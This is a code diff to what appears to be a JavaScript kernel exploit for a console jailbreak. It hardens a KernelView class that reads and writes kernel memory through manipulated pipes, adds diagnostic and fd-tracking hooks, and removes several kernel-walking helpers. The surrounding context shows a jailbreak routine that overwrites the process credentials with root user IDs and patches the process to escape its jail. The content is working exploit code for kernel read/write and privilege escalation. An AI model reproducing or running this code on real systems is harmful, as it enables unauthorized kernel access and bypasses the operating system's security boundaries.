@@ -88,6 +88,20 @@ fn.mmap = new NativeFunction(0x1dd, 'bint');
 fn.mname = new NativeFunction(0x24c, 'number');
 fn.jitshm_create = new NativeFunction(0x215, 'number');
 fn.kexec = new NativeFunction(0x295, 'number');
+
+// Track fd lifecycle without changing syscall semantics. The exploit keeps
+// using fn.close.invoke(fd) and still receives the original return value.
+if (typeof diag !== 'undefined') {
+  const native_close = fn.close;
+
+  fn.close = {
+    invoke(fd) {
+      const ret = native_close.invoke(fd);
+      diag.on_close(fd, ret);
+      return ret;
+    },
+  };
+}
 //#endregion
 //#region Classes
 class KernelView extends DataView {
@@ -104,6 +118,7 @@ class KernelView extends DataView {
 
     this.master_pipe = master_pipe.slice();
     this.victim_pipe = victim_pipe.slice();
+    this.broken = false;
 
     if (fn.fcntl.invoke(this.master_pipe[0], F_SETFL, O_NONBLOCK) === -1) {
       throw new SyscallError(`Unable to fcntl fd ${this.master_pipe[0]}`);
@@ -123,6 +138,12 @@ class KernelView extends DataView {
 
     this.pipe_buf = pipebuf.new();
     this.pipe_buf.size = PAGE_SIZE;
+  }
+
+  _check() {
+    if (this.broken) {
+      throw new SyscallError('KernelView broken: previous KARW operation failed');
+    }
   }
 
   free() {
@@ -150,7 +171,7 @@ class KernelView extends DataView {
   }
 
   set pipe_count(count) {
-    if (count < 0 && count > 0xffffffff) {
+    if (count < 0 || count > 0xffffffff) {
       throw new RangeError(`count ${count} out of range !!`);
     }
 
@@ -158,22 +179,31 @@ class KernelView extends DataView {
   }
 
   flush() {
-    if (fn.write.invoke(this.master_pipe[1], this.pipe_buf.addr, pipebuf.sizeof) === -1n) {
+    this._check();
+
+    const written = fn.write.invoke(this.master_pipe[1], this.pipe_buf.addr, pipebuf.sizeof);
+    if (written.eq(-1) || !written.eq(pipebuf.sizeof)) {
+      this.broken = true;
       throw new SyscallError(`Unable to write to fd ${this.master_pipe[1]} !!`);
     }
 
-    if (fn.read.invoke(this.master_pipe[0], this.pipe_buf.addr, pipebuf.sizeof) === -1n) {
+    const readed = fn.read.invoke(this.master_pipe[0], this.pipe_buf.addr, pipebuf.sizeof);
+    if (readed.eq(-1) || !readed.eq(pipebuf.sizeof)) {
+      this.broken = true;
       throw new SyscallError(`Unable to read from fd ${this.master_pipe[0]} !!`);
     }
   }
 
   kread(dst, src, size) {
+    this._check();
+
     this.pipe_backing = src;
     this.pipe_count = size;
     this.flush();
 
     const n = fn.read.invoke(this.victim_pipe[0], dst, size);
-    if (n.eq(-1)) {
+    if (n.eq(-1) || !n.eq(size)) {
+      this.broken = true;
       throw new SyscallError(`Unable to read from fd ${this.victim_pipe[0]} !!`);
     }
 
@@ -181,12 +211,15 @@ class KernelView extends DataView {
   }
 
   kwrite(dst, src, size) {
+    this._check();
+
     this.pipe_backing = dst;
     this.pipe_count = size;
     this.flush();
 
     const n = fn.write.invoke(this.victim_pipe[1], src, size);
-    if (n.eq(-1)) {
+    if (n.eq(-1) || !n.eq(size)) {
+      this.broken = true;
       throw new SyscallError(`Unable to write to fd ${this.victim_pipe[1]} !!`);
     }
 
@@ -194,6 +227,7 @@ class KernelView extends DataView {
   }
 
   getFloat32(byteOffset, littleEndian = false) {
+    this._check();
     super.setBInt(0, 0, true);
 
     this.kread(this.dv_backing, this.pipe_backing.add(byteOffset), 4);
@@ -202,12 +236,16 @@ class KernelView extends DataView {
   }
 
   getFloat64(byteOffset, littleEndian = false) {
+    this._check();
+    super.setBInt(0, 0, true);
+
     this.kread(this.dv_backing, this.pipe_backing.add(byteOffset), 8);
 
     return super.getFloat64(0, littleEndian);
   }
 
   getInt8(byteOffset) {
+    this._check();
     super.setBInt(0, 0, true);
 
     this.kread(this.dv_backing, this.pipe_backing.add(byteOffset), 1);
@@ -216,6 +254,7 @@ class KernelView extends DataView {
   }
 
   getInt16(byteOffset, littleEndian = false) {
+    this._check();
     super.setBInt(0, 0, true);
 
     this.kread(this.dv_backing, this.pipe_backing.add(byteOffset), 2);
@@ -224,6 +263,7 @@ class KernelView extends DataView {
   }
 
   getInt32(byteOffset, littleEndian = false) {
+    this._check();
     super.setBInt(0, 0, true);
 
     this.kread(this.dv_backing, this.pipe_backing.add(byteOffset), 4);
@@ -232,6 +272,7 @@ class KernelView extends DataView {
   }
 
   getUint8(byteOffset) {
+    this._check();
     super.setBInt(0, 0, true);
 
     this.kread(this.dv_backing, this.pipe_backing.add(byteOffset), 1);
@@ -240,6 +281,7 @@ class KernelView extends DataView {
   }
 
   getUint16(byteOffset, littleEndian = false) {
+    this._check();
     super.setBInt(0, 0, true);
 
     this.kread(this.dv_backing, this.pipe_backing.add(byteOffset), 2);
@@ -248,6 +290,7 @@ class KernelView extends DataView {
   }
 
   getUint32(byteOffset, littleEndian = false) {
+    this._check();
     super.setBInt(0, 0, true);
 
     this.kread(this.dv_backing, this.pipe_backing.add(byteOffset), 4);
@@ -256,12 +299,16 @@ class KernelView extends DataView {
   }
 
   getBInt(byteOffset, littleEndian = false) {
+    this._check();
+    super.setBInt(0, 0, true);
+
     this.kread(this.dv_backing, this.pipe_backing.add(byteOffset), 8);
 
     return super.getBInt(0, littleEndian);
   }
 
   setFloat32(byteOffset, value, littleEndian = false) {
+    this._check();
     super.setBInt(0, 0, true);
     super.setFloat32(0, value, littleEndian);
 
@@ -269,12 +316,14 @@ class KernelView extends DataView {
   }
 
   setFloat64(byteOffset, value, littleEndian = false) {
+    this._check();
     super.setFloat64(0, value, littleEndian);
 
     this.kwrite(this.pipe_backing.add(byteOffset), this.dv_backing, 8);
   }
 
   setInt8(byteOffset, value) {
+    this._check();
     super.setBInt(0, 0, true);
     super.setInt8(0, value);
 
@@ -282,6 +331,7 @@ class KernelView extends DataView {
   }
 
   setInt16(byteOffset, value, littleEndian = false) {
+    this._check();
     super.setBInt(0, 0, true);
     super.setInt16(0, value, littleEndian);
 
@@ -289,6 +339,7 @@ class KernelView extends DataView {
   }
 
   setInt32(byteOffset, value, littleEndian = false) {
+    this._check();
     super.setBInt(0, 0, true);
     super.setInt32(0, value, littleEndian);
 
@@ -296,6 +347,7 @@ class KernelView extends DataView {
   }
 
   setUint8(byteOffset, value) {
+    this._check();
     super.setBInt(0, 0, true);
     super.setUint8(0, value);
 
@@ -303,6 +355,7 @@ class KernelView extends DataView {
   }
 
   setUint16(byteOffset, value, littleEndian = false) {
+    this._check();
     super.setBInt(0, 0, true);
     super.setUint16(0, value, littleEndian);
 
@@ -310,6 +363,7 @@ class KernelView extends DataView {
   }
 
   setUint32(byteOffset, value, littleEndian = false) {
+    this._check();
     super.setBInt(0, 0, true);
     super.setUint32(0, value, littleEndian);
 
@@ -317,6 +371,7 @@ class KernelView extends DataView {
   }
 
   setBInt(byteOffset, value, littleEndian = false) {
+    this._check();
     super.setBInt(0, value, littleEndian);
 
     this.kwrite(this.pipe_backing.add(byteOffset), this.dv_backing, 8);
@@ -391,10 +446,14 @@ function free_rthdr(sock) {
   }
 }
 
-function make_socket(domain, type, protocol = 0) {
+function make_socket(domain, type, protocol = 0, tag = 'socket') {
   const sock = fn.socket.invoke(domain, type, protocol);
   if (sock === -1) {
     throw new SyscallError('Unable to create socket !!');
+  }
+
+  if (typeof diag !== 'undefined') {
+    diag.track_fd(sock, tag);
   }
 
   return sock;
@@ -410,91 +469,16 @@ function make_socketpair(domain, type, protocol = 0) {
   const sock0 = arw.view(pair_addr).getInt32(0, true);
   const sock1 = arw.view(pair_addr).getInt32(4, true);
 
+  if (typeof diag !== 'undefined') {
+    diag.track_fd(sock0, 'socketpair');
+    diag.track_fd(sock1, 'socketpair');
+  }
+
   mem.free(pair_addr);
 
   return [sock0, sock1];
 }
 
-function make_karw_pipe() {
-  [master_pipe[0], master_pipe[1]] = make_pipe();
-  [victim_pipe[0], victim_pipe[1]] = make_pipe();
-
-  logger.debug(`master_pipe: ${master_pipe}`);
-  logger.debug(`victim_pipe: ${victim_pipe}`);
-}
-
-function free_karw_pipe() {
-  if (kv === undefined) {
-    for (const fd of master_pipe) {
-      if (!Number.isFinite(fd) || fd === 0) {
-        continue;
-      }
-
-      if (fn.close.invoke(fd) === -1) {
-        throw new SyscallError(`Unable to close fd ${fd} !!`);
-      }
-    }
-
-    for (const fd of victim_pipe) {
-      if (!Number.isFinite(fd) || fd === 0) {
-        continue;
-      }
-
-      if (fn.close.invoke(fd) === -1) {
-        throw new SyscallError(`Unable to close fd ${fd} !!`);
-      }
-    }
-  }
-}
-
-function name2oid(name) {
-  if (typeof name !== 'string') {
-    throw new Error('Not a string !!');
-  }
-
-  if (name.length === 0) {
-    throw new Error('Empty string !!');
-  }
-
-  const parts = name.split('.');
-  if (parts.some((part) => part.trim().length === 0)) {
-    throw new Error('Invalid format !!');
-  }
-
-  const oid = new Uint32Array([0, 3]); // sysctl.name2oid
-  const mib = new Uint32Array(parts.length);
-
-  const mib_len = mem.alloc(8);
-  arw.view(mib_len).setUint32(0, mib.byteLength, true);
-
-  if (fn.sysctl.invoke(oid.buffer.data(), oid.length, mib.buffer.data(), mib_len, name, name.length) === -1) {
-    throw new SyscallError('Unable to sysctl !!');
-  }
-
-  mem.free(mib_len);
-
-  return mib;
-}
-
-function oidfmt(oid) {
-  if (oid.length === 0) {
-    throw new Error('Empty oid !!');
-  }
-
-  const oid2kind = new Uint32Array([0, 4, ...oid]); // sysctl.oidfmt
-  const out = new Uint32Array(2);
-
-  const out_len = mem.alloc(8);
-  arw.view(out_len).setUint32(0, out.byteLength, true);
-
-  logger.debug(oid2kind.hex());
-
-  if (fn.sysctl.invoke(oid2kind.buffer.data(), oid2kind.length, out.buffer.data(), out_len, 0, 0) === -1) {
-    throw new SyscallError('Unable to sysctl !!');
-  }
-
-  return { kind: out[0], fmt: String.fromCharCode(out[1]) };
-}
 
 function kview(addr) {
   if (kv === undefined) {
@@ -508,117 +492,33 @@ function kview(addr) {
   return kv;
 }
 
-function fget(fd) {
-  return kview(fdt_ofiles).getBInt(fd * k_filedesc_sizeof, true);
-}
-
-function fput(fd, fp) {
-  return kview(fdt_ofiles).getBInt(fd * k_filedesc_sizeof, fp, true);
-}
-
-function fhold(fp) {
-  const f_count = kview(fp).getInt32(0x28, true);
-  kview(fp).setInt32(0x28, f_count + 1, true);
-}
-
-function get_in6p_outputopts(fd) {
-  const fp = fget(fd);
-  const f_data = kview(fp).getBInt(0, true);
-  const so_pcb = kview(f_data).getBInt(0x18, true);
-  return kview(so_pcb).getBInt(k_in6p_outputopts, true); // in6p_outputopts
-}
-
-function get_pktinfo_from_so(fd) {
-  return kview(get_in6p_outputopts(fd)).getBInt(0x10, true); // ip6po_pktinfo
-}
-
-function get_rthdr_from_so(fd) {
-  return kview(get_in6p_outputopts(fd)).getBInt(k_ip6po_rthdr, true); // ip6po_rthdr
-}
-
-function remove_pktinfo_from_so(fd) {
-  kview(get_in6p_outputopts(fd)).setBInt(0x10, 0, true); // ip6po_pktinfo
-}
-
-function remove_rthdr_from_so(fd) {
-  kview(get_in6p_outputopts(fd)).setBInt(k_ip6po_rthdr, 0, true); // ip6po_rthdr
-}
-
-function inc_karw_pipe_refcnt() {
-  fhold(fget(master_pipe[0]));
-  fhold(fget(master_pipe[1]));
-  fhold(fget(victim_pipe[0]));
-  fhold(fget(victim_pipe[1]));
-}
-
-function pfind(pid) {
-  let p = kview(allproc).getBInt(0, true);
-  while (p.neq(0)) {
-    const p_pid = kview(p).getInt32(k_proc_pid, true);
-    if (p_pid === pid) break;
-
-    p = kview(p).getBInt(0, true); // p_list.le_next
-  }
-
-  return p;
-}
-
-function find_all_proc() {
-  if (allproc !== undefined) {
-    return;
-  }
-
-  logger.info('Finding allproc...');
-
-  const tmp_pipe = make_pipe();
-
-  try {
-    const pid = fn.getpid.invoke();
-    const pid_addr = mem.alloc(4);
-    arw.view(pid_addr).setInt32(0, pid, true);
-
-    if (fn.ioctl.invoke(tmp_pipe[0], FIOSETOWN, pid_addr) === -1) {
-      throw new SyscallError(`Unable to ioctl fd ${tmp_pipe[0]} !!`);
-    }
-
-    mem.free(pid_addr);
-
-    const fp = fget(tmp_pipe[0]);
-    const f_data = kview(fp).getBInt(0, true);
-    const pipe_sigio = kview(f_data).getBInt(k_pipe_sigio, true);
-    let p = kview(pipe_sigio).getBInt(0, true);
-
-    const mask = new BInt('0xffffffff00000000');
-    while (p.and(mask).neq(mask)) {
-      p = kview(p).getBInt(8, true); // p_list.le_prev
-    }
-
-    allproc = p;
-    logger.info(`allproc: ${allproc}`);
-  } finally {
-    for (const fd of tmp_pipe) {
-      if (fd === 0) {
-        continue;
-      }
-
-      if (fn.close.invoke(fd) === -1) {
-        throw new SyscallError(`Unable to close fd ${fd} !!`);
-      }
-    }
-  }
-}
-
 function jailbreak() {
   logger.info('Initiate jailbreak...');
 
+  validate_impl_stage('JAILBREAK');
+  if (typeof diag !== 'undefined') {
+    diag.checkpoint('JAILBREAK', 'start');
+  }
+
   const p = pfind(fn.getpid.invoke());
   const kp = pfind(0);
+
+  if (typeof diag !== 'undefined') {
+    diag.validate_pointer('p', p);
+    diag.validate_pointer('kp', kp);
+  }
 
   // Patch credentials and capabilities
   const p_ucred = kview(p).getBInt(0x40, true);
   const kp_ucred = kview(kp).getBInt(0x40, true);
 
   const prison0 = kview(kp_ucred).getBInt(0x30, true);
+
+  if (typeof diag !== 'undefined') {
+    diag.validate_pointer('p_ucred', p_ucred);
+    diag.validate_pointer('kp_ucred', kp_ucred);
+    diag.validate_pointer('prison0', prison0);
+  }
 
   kview(p_ucred).setInt32(0x04, 0, true); // cr_uid
   kview(p_ucred).setInt32(0x08, 0, true); // cr_ruid
@@ -635,22 +535,50 @@ function jailbreak() {
   patch_proc(p, kp);
 
   logger.info('Achieved jailbreak !!');
+
+  if (typeof diag !== 'undefined') {
+    diag.checkpoint('JAILBREAK', 'done');
+  }
 }
 
 async function kernel_main() {
   logger.info('===KERNEL===');
 
+  validate_impl_stage('KARW');
   await exploit();
+
+  if (typeof diag !== 'undefined') {
+    diag.checkpoint('KARW', 'exploit returned');
+  }
 
   find_all_proc();
 
+  if (typeof diag !== 'undefined') {
+    diag.validate_kernel_base('kernel_base', kernel_base);
+    diag.validate_pointer('allproc', allproc, { align: 8 });
+  }
+
   // Avoid reapplying if already done
   if (fn.setuid.invoke(0) === -1) {
+    if (typeof diag !== 'undefined') {
+      diag.checkpoint('JAILBREAK', 'patching credentials');
+    }
+
     jailbreak();
 
     notify('Jailbroken !!');
 
     await post_jailbreak();
+  }
+
+  if (typeof diag !== 'undefined') {
+    diag.summary();
+  }
+  if (typeof mem !== 'undefined' && typeof mem.summary === 'function') {
+    mem.summary();
+  }
+  if (typeof exploitContext !== 'undefined') {
+    logger.info(`[context] ${JSON.stringify(exploitContext.status())}`);
   }
 
   logger.info('===END===');
